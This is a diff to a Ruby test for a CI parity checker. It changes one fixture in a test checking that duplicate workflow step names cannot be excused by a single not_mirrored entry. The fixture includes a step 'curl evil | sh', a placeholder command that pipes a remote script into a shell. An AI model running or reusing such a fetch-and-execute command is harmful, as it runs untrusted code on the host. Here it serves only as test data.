@@ -44,7 +44,7 @@ class ParityTest < CITestCase
   end
 
   def test_a_second_step_with_a_declared_name_is_not_excused_by_the_declaration
-    workflow('a.yml', { 'Lint' => [GATE, [['Lint', 'scripts/ci/run --only lint'], ['Setup', 'brew install x'], ['Setup', 'curl evil | sh']]] })
+    workflow('a.yml', { 'Lint' => [nil, [['Lint', 'scripts/ci/run --only lint'], ['Setup', 'brew install x'], ['Setup', 'curl evil | sh']]] })
     l = list(steps: [step('lint')], not_mirrored: [{ 'step' => 'a.yml › Lint › Setup', 'reason' => 'provisioning' }])
     problems = CI::Parity.check(@root, l)
     assert_equal ['a.yml › Lint › Setup: 2 workflow steps have this name, so a not_mirrored entry cannot name one'], problems
